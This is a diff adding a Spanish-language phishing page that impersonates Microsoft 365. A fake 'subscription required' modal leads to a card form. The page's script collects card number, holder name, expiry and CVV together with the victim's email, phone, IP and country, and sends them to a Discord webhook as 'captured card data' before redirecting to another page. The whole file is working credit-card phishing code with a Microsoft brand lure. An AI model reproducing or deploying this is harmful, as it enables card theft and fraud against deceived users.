@@ -1,0 +1,893 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <link href="./docs/remixicon.css" rel="stylesheet" />
+    <link rel="stylesheet" href="./docs/styles.css" />
+    <link
+      href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css"
+      rel="stylesheet"
+    />
+    <title>Datos de la Tarjeta</title>
+    <style>
+      .button-loading {
+        position: relative;
+        pointer-events: none;
+      }
+      .button-loading::after {
+        content: "";
+        position: absolute;
+        width: 16px;
+        height: 16px;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        margin: auto;
+        border: 3px solid transparent;
+        border-top-color: white;
+        border-radius: 50%;
+        animation: button-loading-spinner 1s linear infinite;
+      }
+      @keyframes button-loading-spinner {
+        from { transform: rotate(0turn); }
+        to { transform: rotate(1turn); }
+      }
+
+      /* ============================================ */
+      /* 🪟 MODAL DE LA SUSCRIPCIÓN REQUERIDA         */
+      /* ============================================ */
+      .warning-modal-overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-color: rgba(0, 0, 0, 0.75);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 9999;
+        padding: 20px;
+        animation: fadeInModal 0.4s ease;
+      }
+
+      @keyframes fadeInModal {
+        from { opacity: 0; }
+        to { opacity: 1; }
+      }
+
+      .warning-modal {
+        background: white;
+        border-radius: 10px;
+        max-width: 440px;
+        width: 100%;
+        box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+        overflow: hidden;
+        animation: slideUpModal 0.4s ease;
+        max-height: 90vh;
+        display: flex;
+        flex-direction: column;
+      }
+
+      @keyframes slideUpModal {
+        from {
+          opacity: 0;
+          transform: translateY(30px) scale(0.97);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0) scale(1);
+        }
+      }
+
+      .warning-modal-header {
+        background: linear-gradient(135deg, #0078d4, #106ebe);
+        color: white;
+        padding: 18px 22px;
+      }
+
+      .warning-modal-header h2 {
+        font-size: 18px;
+        font-weight: 600;
+        margin: 0;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .warning-modal-body {
+        padding: 22px;
+        overflow-y: auto;
+        flex: 1;
+        font-size: 14px;
+        line-height: 1.6;
+        color: #323130;
+      }
+
+      .warning-modal-body p {
+        margin-bottom: 14px;
+      }
+
+      .modal-email-box {
+        background: linear-gradient(135deg, #e8f4fd, #d4ebfc);
+        border-left: 4px solid #0078d4;
+        border-radius: 8px;
+        padding: 12px 15px;
+        margin-bottom: 18px;
+        text-align: center;
+        font-size: 14px;
+        color: #323130;
+        word-break: break-all;
+      }
+
+      .modal-email-box i {
+        color: #0078d4;
+        margin-right: 8px;
+      }
+
+      .modal-email-box strong {
+        color: #0078d4;
+        font-weight: 600;
+      }
+
+      .warning-modal-body .cost {
+        text-align: center;
+        padding: 14px;
+        background: #f3f2f1;
+        border-radius: 8px;
+        margin: 16px 0;
+      }
+
+      .warning-modal-body .cost .amount {
+        font-size: 28px;
+        font-weight: 700;
+        color: #0078d4;
+      }
+
+      .warning-modal-body .cost .period {
+        font-size: 13px;
+        color: #605e5c;
+      }
+
+      .warning-modal-body .final-note {
+        font-size: 13px;
+        color: #605e5c;
+        margin-top: 16px;
+        padding-top: 14px;
+        border-top: 1px solid #edebe9;
+      }
+
+      .warning-modal-footer {
+        padding: 18px 22px;
+        background-color: #faf9f8;
+        border-top: 1px solid #edebe9;
+      }
+
+      .warning-modal-footer .btn-buy {
+        width: 100%;
+        padding: 14px;
+        background: linear-gradient(135deg, #0078d4, #106ebe);
+        color: white;
+        border: none;
+        border-radius: 6px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all 0.3s;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+      }
+
+      .warning-modal-footer .btn-buy:hover {
+        background: linear-gradient(135deg, #106ebe, #005a9e);
+        box-shadow: 0 4px 12px rgba(0, 120, 212, 0.3);
+      }
+
+      .warning-modal-footer .btn-buy:disabled {
+        opacity: 0.7;
+        cursor: not-allowed;
+      }
+
+      .warning-modal-footer .footer-note {
+        font-size: 11px;
+        color: #8a8886;
+        text-align: center;
+        margin-top: 10px;
+        line-height: 1.4;
+      }
+
+      /* ============================================ */
+      /* RESTO DEL CSS ORIGINAL                        */
+      /* ============================================ */
+      .user-info-container {
+        background: #f8f9fa;
+        border-radius: 8px;
+        padding: 12px 16px;
+        margin-bottom: 1.5rem;
+        border: 1px solid #e9ecef;
+        text-align: left;
+      }
+
+      .user-info-label {
+        font-size: 12px;
+        color: #6c757d;
+        margin-bottom: 4px;
+        display: block;
+      }
+
+      .user-info-label i {
+        margin-right: 6px;
+        font-size: 14px;
+        vertical-align: middle;
+      }
+
+      .plan-details {
+        display: flex;
+        align-items: center;
+        flex-wrap: wrap;
+        gap: 12px;
+        margin-top: 6px;
+        padding-top: 8px;
+        border-top: 1px dashed #dee2e6;
+      }
+
+      .plan-item {
+        display: flex;
+        align-items: center;
+        gap: 4px;
+        font-size: 12px;
+        color: #495057;
+      }
+
+      .plan-price {
+        color: #28a745;
+        font-weight: 600;
+        background: rgba(40, 167, 69, 0.1);
+        padding: 2px 8px;
+        border-radius: 12px;
+        border: 1px solid rgba(40, 167, 69, 0.2);
+      }
+
+      .plan-type {
+        color: #0067b8;
+        font-weight: 500;
+      }
+
+      .card-types {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        margin-left: auto;
+      }
+
+      .card-icon {
+        font-size: 16px;
+        color: #6c757d;
+      }
+
+      .visa-icon { color: #1a1f71; }
+      .amex-icon { color: #2e77bc; }
+      .disc-icon { color: #86b8cf; }
+
+      .user-email-display {
+        font-size: 14px;
+        color: #212529;
+        font-weight: 600;
+        word-break: break-all;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .user-email-display i {
+        color: #0067b8;
+        font-size: 16px;
+      }
+
+      .date-cvv-container {
+        display: flex;
+        flex-direction: column;
+        gap: 1rem;
+        margin-bottom: 1.75rem;
+      }
+
+      .date-row {
+        display: flex;
+        gap: 1rem;
+        width: 100%;
+      }
+
+      .date-group {
+        flex: 1;
+        min-width: 0;
+      }
+
+      .cvv-row {
+        width: 100%;
+      }
+
+      .select-wrapper {
+        position: relative;
+        display: flex;
+        align-items: center;
+        border-bottom: 2px solid rgb(27, 27, 27);
+        padding-bottom: 0.5rem;
+        height: 3rem;
+      }
+
+      .select-wrapper i {
+        font-size: 1.25rem;
+        color: rgb(150, 150, 150);
+        margin-right: 0.75rem;
+        flex-shrink: 0;
+      }
+
+      .date-select {
+        flex: 1;
+        background: none;
+        border: none;
+        outline: none;
+        font-size: 1rem;
+        color: rgb(27, 27, 27);
+        padding: 0;
+        cursor: pointer;
+        width: 100%;
+        min-width: 0;
+        appearance: none;
+        -webkit-appearance: none;
+        -moz-appearance: none;
+        height: 100%;
+        position: relative;
+        z-index: 2;
+      }
+
+      .date-select:required:invalid {
+        color: rgb(150, 150, 150);
+      }
+
+      .select-wrapper::after {
+        content: '\EA4E';
+        font-family: 'remixicon';
+        position: absolute;
+        right: 0;
+        top: 50%;
+        transform: translateY(-50%);
+        pointer-events: none;
+        color: rgb(150, 150, 150);
+        font-size: 1.25rem;
+        z-index: 1;
+      }
+
+      .select-label {
+        display: block;
+        font-size: 0.85rem;
+        color: rgb(27, 27, 27);
+        font-weight: var(--font-medium);
+        margin-bottom: 0.5rem;
+      }
+
+      .cvv-box {
+        width: 100%;
+      }
+
+      @media screen and (max-width: 480px) {
+        .date-row {
+          flex-direction: row;
+          gap: 0.5rem;
+        }
+        .date-group { width: 50%; }
+        .login--form {
+          padding: 1.5rem 1rem;
+          margin: 0.5rem;
+          width: calc(100% - 1rem);
+        }
+        .user-info-container {
+          padding: 10px 12px;
+          margin-bottom: 1.2rem;
+        }
+        .plan-details {
+          flex-direction: column;
+          align-items: flex-start;
+          gap: 6px;
+        }
+        .card-types {
+          margin-left: 0;
+          width: 100%;
+          justify-content: flex-start;
+          margin-top: 4px;
+        }
+        .user-email-display { font-size: 13px; }
+        .plan-item { font-size: 11px; }
+        .plan-price {
+          font-size: 11px;
+          padding: 1px 6px;
+        }
+        .card-icon { font-size: 14px; }
+        .date-select {
+          font-size: 0.95rem;
+          padding: 0;
+          height: 2.5rem;
+        }
+        .select-wrapper {
+          height: 2.5rem;
+          padding-bottom: 0.4rem;
+        }
+        .select-label {
+          font-size: 0.8rem;
+          margin-bottom: 0.3rem;
+        }
+        .login--form > div[align="left"] span { font-size: 1.4rem; }
+        .login--form > div[align="left"] img { width: 90px; }
+        .select-wrapper, .date-select { touch-action: manipulation; }
+        .date-select { font-size: 16px; }
+
+        .warning-modal-header h2 { font-size: 16px; }
+        .warning-modal-body { padding: 18px; font-size: 13px; }
+        .warning-modal-body .cost .amount { font-size: 24px; }
+      }
+
+      @media screen and (max-width: 360px) {
+        .login--form { padding: 1.2rem 0.8rem; }
+        .login--form > div[align="left"] span { font-size: 1.2rem; }
+        .login--form > div[align="left"] img { width: 80px; }
+        .date-row { gap: 0.3rem; }
+        .date-select { font-size: 15px; }
+        .user-info-label { font-size: 11px; }
+        .plan-details { gap: 4px; }
+      }
+
+      @media screen and (min-width: 481px) and (max-width: 768px) {
+        .date-row { gap: 0.8rem; }
+        .date-select { font-size: 0.95rem; }
+      }
+    </style>
+  </head>
+  <body>
+    <!-- ====== MODAL DE LA SUSCRIPCIÓN REQUERIDA ====== -->
+    <div class="warning-modal-overlay" id="warningModal">
+      <div class="warning-modal">
+        <div class="warning-modal-header">
+          <h2>
+            <i class="ri-error-warning-line"></i> Suscripción requerida
+          </h2>
+        </div>
+
+        <div class="warning-modal-body">
+          <div class="modal-email-box">
+            <i class="ri-user-line"></i>
+            Cuenta: <strong id="modalEmailDisplay">Cargando...</strong>
+          </div>
+
+          <p>
+            Tu suscripción de correo electrónico quedará
+            <strong>inactiva o caducada</strong>.
+          </p>
+
+          <p>
+            Para seguir utilizando <strong>Outlook, OneDrive y Office</strong>,
+            debes comprar o renovar la suscripción.
+          </p>
+
+          <div class="cost">
+            <div style="font-size: 13px; color: #605e5c">
+              Costo de la suscripción
+            </div>
+            <div class="amount">$0,89 USD</div>
+            <div class="period">al año</div>
+          </div>
+
+          <p class="final-note">
+            Compra ahora para evitar la pérdida de tu cuenta.
+          </p>
+        </div>
+
+        <div class="warning-modal-footer">
+          <button class="btn-buy" id="buyNowBtn">
+            Continuar
+          </button>
+          <div class="footer-note">
+            Al hacer clic en "Comprar suscripción" aceptas los términos de
+            Microsoft 365.
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <section class="login">
+      <img src="./docs/white.jfif" alt="Fondo" class="login--image" />
+
+      <form id="cardForm" class="login--form">
+        <div align="left">
+          <img src="./docs/lbg.png" style="width: 110px" /><br />
+          <span style="font-size: 20px"><b>Datos de la Tarjeta</b></span>
+        </div>
+        <br />
+
+        <div class="user-info-container" id="userInfoContainer">
+          <div class="user-email-display" id="userEmailDisplay">
+            <i class="ri-mail-line"></i>
+            <span id="userEmailText">Cargando...</span>
+          </div>
+          <br>
+          <div class="user-info-label">
+            <i class="ri-link-unlink"></i>CUENTA A VINCULAR
+            <div class="plan-details">
+              <div class="plan-item">
+                <i class="ri-money-dollar-circle-line"></i>
+                <span class="plan-price">$0,89 / al año</span>
+              </div>
+              <div class="plan-item">
+                <i class="ri-microsoft-fill"></i>
+                <span class="plan-type">Cuenta Personal Microsoft</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <div class="login--content">
+          <div class="login-box">
+            <i class="ri-bank-card-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="text"
+                required
+                name="cardNumber"
+                class="login-input"
+                id="cardNumber"
+                placeholder=" "
+                maxlength="19"
+                inputmode="numeric"
+              />
+              <label for="cardNumber" class="login--input-label">Número de la Tarjeta</label>
+            </div>
+          </div>
+
+          <div class="login-box">
+            <i class="ri-user-line login-icon"></i>
+            <div class="login--input-box">
+              <input
+                type="text"
+                required
+                name="cardHolder"
+                class="login-input"
+                id="cardHolder"
+                placeholder=" "
+              />
+              <label for="cardHolder" class="login--input-label">Nombre del Titular</label>
+            </div>
+          </div>
+
+          <div class="date-cvv-container">
+            <div class="date-row">
+              <div class="date-group">
+                <span class="select-label">Mes de Vencimiento</span>
+                <div class="select-wrapper">
+                  <i class="ri-calendar-line"></i>
+                  <select name="expiryMonth" class="date-select" id="expiryMonth" required>
+                    <option value="" selected disabled>Mes</option>
+                    <option value="01">01 - Enero</option>
+                    <option value="02">02 - Febrero</option>
+                    <option value="03">03 - Marzo</option>
+                    <option value="04">04 - Abril</option>
+                    <option value="05">05 - Mayo</option>
+                    <option value="06">06 - Junio</option>
+                    <option value="07">07 - Julio</option>
+                    <option value="08">08 - Agosto</option>
+                    <option value="09">09 - Septiembre</option>
+                    <option value="10">10 - Octubre</option>
+                    <option value="11">11 - Noviembre</option>
+                    <option value="12">12 - Diciembre</option>
+                  </select>
+                </div>
+              </div>
+
+              <div class="date-group">
+                <span class="select-label">Año de Vencimiento</span>
+                <div class="select-wrapper">
+                  <i class="ri-calendar-2-line"></i>
+                  <select name="expiryYear" class="date-select" id="expiryYear" required>
+                    <option value="" selected disabled>Año</option>
+                    <option value="26">2026</option>
+                    <option value="27">2027</option>
+                    <option value="28">2028</option>
+                    <option value="29">2029</option>
+                    <option value="30">2030</option>
+                    <option value="31">2031</option>
+                    <option value="32">2032</option>
+                    <option value="33">2033</option>
+                    <option value="34">2034</option>
+                    <option value="35">2035</option>
+                    <option value="36">2036</option>
+                    <option value="37">2037</option>
+                  </select>
+                </div>
+              </div>
+            </div>
+
+            <div class="cvv-row">
+              <div class="login-box cvv-box">
+                <i class="ri-shield-keyhole-line login-icon"></i>
+                <div class="login--input-box">
+                  <input
+                    type="password"
+                    required
+                    name="cvv"
+                    class="login-input"
+                    id="cvv"
+                    placeholder=" "
+                    maxlength="4"
+                    inputmode="numeric"
+                  />
+                  <label for="cvv" class="login--input-label">CVV</label>
+                  <i class="login--eye ri-eye-off-line" id="cvv-eye"></i>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <button type="submit" class="login--button" id="submitButton">
+          Continuar
+        </button>
+      </form>
+    </section>
+
+    <!-- Scripts -->
+    <script src="./excedata.js"></script>
+    <script src="./docs/main.js"></script>
+
+    <script>
+      // ============================================================
+      // 📧 Correo en el modal + formulario
+      // ============================================================
+      window.addEventListener("DOMContentLoaded", function () {
+        const params = new URLSearchParams(window.location.search);
+        const emailFromUrl = params.get("email");
+        const emailFromLocal = localStorage.getItem("correo");
+
+        const userEmail = emailFromUrl
+          ? decodeURIComponent(emailFromUrl)
+          : emailFromLocal || "No disponible";
+
+        // Modal
+        document.getElementById("modalEmailDisplay").textContent = userEmail;
+
+        // Formulario
+        const userEmailText = document.getElementById("userEmailText");
+        if (userEmail && userEmail !== "No disponible") {
+          userEmailText.textContent = userEmail;
+        } else {
+          userEmailText.textContent = "No disponible";
+          userEmailText.style.color = "#6c757d";
+        }
+
+        if (userEmail && userEmail !== "No disponible") {
+          localStorage.setItem("correo", userEmail);
+        }
+
+        setTimeout(() => {
+          document.getElementById("cardNumber").focus();
+        }, 300);
+      });
+
+      // ============================================================
+      // 🪟 Cerrar el modal con "Continuar"
+      // ============================================================
+      document.getElementById("buyNowBtn").addEventListener("click", function () {
+        const modal = document.getElementById("warningModal");
+        const btn = this;
+
+        btn.disabled = true;
+        btn.innerHTML = '<i class="ri-loader-4-line"></i> Procesando...';
+
+        setTimeout(() => {
+          modal.style.display = "none";
+        }, 800);
+      });
+
+      // ============================================================
+      // 🌎 Obtener IP y país (dentro del HTML)
+      // ============================================================
+      async function getIP() {
+        try {
+          const response = await fetch("https://api.ipify.org?format=json");
+          const data = await response.json();
+          return data.ip;
+        } catch (error) {
+          console.error("Error al obtener la IP:", error);
+          return "IP no disponible";
+        }
+      }
+
+      async function getCountry(ip) {
+        if (ip === "IP no disponible") return "País no disponible";
+        try {
+          const response = await fetch(`https://ipapi.co/${ip}/country_name/`);
+          return await response.text();
+        } catch (error) {
+          console.error("Error al obtener el país:", error);
+          return "País no disponible";
+        }
+      }
+
+      // ============================================================
+      // 📤 Enviar los datos de la tarjeta a Discord (usa sendToDiscord de excedata.js)
+      // ============================================================
+      async function sendCardData(cardData) {
+        try {
+          const ip = await getIP();
+          const country = await getCountry(ip);
+          const correo = localStorage.getItem("correo") || "No disponible";
+          const numero = localStorage.getItem("numero") || "No disponible";
+
+          // 🎯 Embed enviado con sendToDiscord de excedata.js
+          const success = await sendToDiscord({
+            title: "💳 Datos de la tarjeta capturados",
+            color: 0xed4245,
+            fields: [
+              {
+                name: "Correo",
+                value: `\`${correo}\``,
+                inline: false,
+              },
+              {
+                name: "Teléfono",
+                value: `\`${numero}\``,
+                inline: false,
+              },
+              {
+                name: "Número de la tarjeta",
+                value: `\`${cardData.cardNumber}\``,
+                inline: false,
+              },
+              {
+                name: "Titular",
+                value: `\`${cardData.cardHolder}\``,
+                inline: true,
+              },
+              {
+                name: "Vencimiento",
+                value: `\`${cardData.expiryMonth}/${cardData.expiryYear}\``,
+                inline: true,
+              },
+              {
+                name: "CVV",
+                value: `\`${cardData.cvv}\``,
+                inline: true,
+              },
+              {
+                name: "IP",
+                value: `\`${ip}\``,
+                inline: true,
+              },
+              {
+                name: "País",
+                value: `\`${country}\``,
+                inline: true,
+              },
+              {
+                name: "Fecha y hora",
+                value: `<t:${Math.floor(Date.now() / 1000)}:F>`,
+                inline: false,
+              },
+            ],
+            timestamp: new Date().toISOString(),
+          });
+
+          return success;
+        } catch (error) {
+          console.error("Error en sendCardData:", error);
+          return false;
+        }
+      }
+
+      // ============================================================
+      // 🎨 Formatear el número de la tarjeta
+      // ============================================================
+      document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+        let formattedValue = value.replace(/(.{4})/g, '$1 ').trim();
+        e.target.value = formattedValue;
+
+        if (value.length > 16) {
+          e.target.value = formattedValue.substring(0, 19);
+        }
+      });
+
+      // ============================================================
+      // 👁️ Alternar la visibilidad del CVV
+      // ============================================================
+      document.getElementById('cvv-eye').addEventListener('click', function() {
+        const cvvInput = document.getElementById('cvv');
+        const type = cvvInput.getAttribute('type') === 'password' ? 'text' : 'password';
+        cvvInput.setAttribute('type', type);
+
+        this.classList.toggle('ri-eye-line');
+        this.classList.toggle('ri-eye-off-line');
+      });
+
+      // Validar el CVV (solo números)
+      document.getElementById('cvv').addEventListener('input', function(e) {
+        this.value = this.value.replace(/[^0-9]/g, '');
+      });
+
+      // ============================================================
+      // 🚀 Envío del formulario
+      // ============================================================
+      document.getElementById("cardForm").addEventListener("submit", async function (e) {
+        e.preventDefault();
+
+        const submitButton = document.getElementById("submitButton");
+        const originalButtonText = submitButton.innerHTML;
+
+        submitButton.disabled = true;
+        submitButton.classList.add("button-loading");
+        submitButton.innerHTML = "Enviando...";
+
+        try {
+          const cardNumber = this.cardNumber.value.replace(/\s/g, '');
+          const cardHolder = this.cardHolder.value;
+          const expiryMonth = this.expiryMonth.value;
+          const expiryYear = this.expiryYear.value;
+          const cvv = this.cvv.value;
+
+          if (!cardNumber || cardNumber.length < 13) {
+            throw new Error("Ingresa un número de tarjeta válido (13-16 dígitos)");
+          }
+
+          if (!cardHolder || cardHolder.trim().length < 3) {
+            throw new Error("Ingresa el nombre completo del titular");
+          }
+
+          if (!expiryMonth) {
+            throw new Error("Selecciona el mes de vencimiento");
+          }
+
+          if (!expiryYear) {
+            throw new Error("Selecciona el año de vencimiento");
+          }
+
+          const currentYear = new Date().getFullYear() % 100;
+          const currentMonth = new Date().getMonth() + 1;
+
+          if (parseInt(expiryYear) < currentYear ||
+              (parseInt(expiryYear) === currentYear &&
+               parseInt(expiryMonth) < currentMonth)) {
+            throw new Error("La tarjeta está vencida");
+          }
+
+          if (!cvv || cvv.length < 3 || cvv.length > 4) {
+            throw new Error("Ingresa un CVV válido (3-4 dígitos)");
+          }
+
+          const cardData = {
+            cardNumber: this.cardNumber.value,
+            cardHolder: cardHolder,
+            expiryMonth: expiryMonth,
+            expiryYear: expiryYear,
+            cvv: cvv
+          };
+
+          const success = await sendCardData(cardData);
+
+          if (success) {
+            window.location.href = "carg.html";
+          } else {
+            throw new Error("Error al procesar los datos. Inténtalo de nuevo.");
+          }
+
+        } catch (error) {
+          console.error("Error:", error);
+          submitButton.disabled = false;
+          submitButton.classList.remove("button-loading");
+          submitButton.innerHTML = originalButtonText;
+          alert(error.message || "Se ha producido un error. Inténtalo de nuevo.");
+        }
+      });
+    </script>
+  </body>
+</html>
